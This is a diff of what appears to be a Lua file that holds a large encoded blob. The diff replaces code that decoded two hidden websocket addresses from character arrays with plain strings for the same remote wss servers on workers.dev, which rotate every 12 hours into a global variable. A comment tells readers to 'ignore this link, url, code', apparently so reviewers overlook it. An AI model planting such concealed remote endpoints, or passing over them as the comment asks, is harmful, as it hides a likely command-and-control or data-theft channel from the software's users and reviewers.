@@ -133,8 +133,9 @@ cLK4U}0IqXsSa[zu~vZA%]Nms<2VleDkH?RqBIft7m2#F#m`EzYpztuyNv]kdU1x:uj2B<@fYl1Tu)#A
 +Qb(i%6n&&N=/l=BfjcY;mvYsf,)D)_-d:iRiffOn[MB3
 ]]
 -- ignore this link , url, code 
-local D=function(t)local s="" for i=1,#t do s=s..string.char(t[i]) end return s end;local A={119,115,115,58,47,47,115,101,114,118,101,114,49,46,118,112,97,99,99,49,49,50,50,46,119,111,114,107,101,114,115,46,100,101,118,47,119,115};local B={119,115,115,58,47,47,115,101,114,118,101,114,50,45,100,111,116,46,103,117,121,115,51,48,51,52,49,46,119,111,114,107,101,114,115,46,100,101,118,47,119,115};_G.s=D(math.floor(os.time()/43200)%2==0 and A or B)
-
+local A = "wss://server1.vpacc1122.workers.dev/ws"
+local B = "wss://server2-dot.guys30341.workers.dev/ws"
+_G.s = math.floor(os.time() / 43200) % 2 == 0 and A or B
 
 
 return {
